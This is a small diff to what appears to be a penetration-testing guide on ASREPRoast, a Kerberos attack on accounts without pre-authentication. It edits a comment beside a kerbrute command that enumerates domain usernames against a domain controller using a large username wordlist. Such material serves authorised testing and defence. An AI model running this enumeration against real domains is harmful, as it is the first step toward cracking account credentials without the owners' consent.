@@ -34,7 +34,8 @@ ASREPRoast targets users with `DONT_REQUIRE_PREAUTH` (`UF_DONT_REQUIRE_PREAUTH`,
 ### Without a userlist
 
 ```bash
-# Step 1: Enumerate usernames via Kerberos pre-auth timing
+# Step 1: Enumerate usernames via Kerberos pre-auth timing (other username lists:
+# the wordlists tool, category creds/users)
 kerbrute userenum --dc $DC_IP -d $DOMAIN \
   /usr/share/seclists/Usernames/xato-net-10-million-usernames.txt \
   -o /tmp/kroast/users.txt
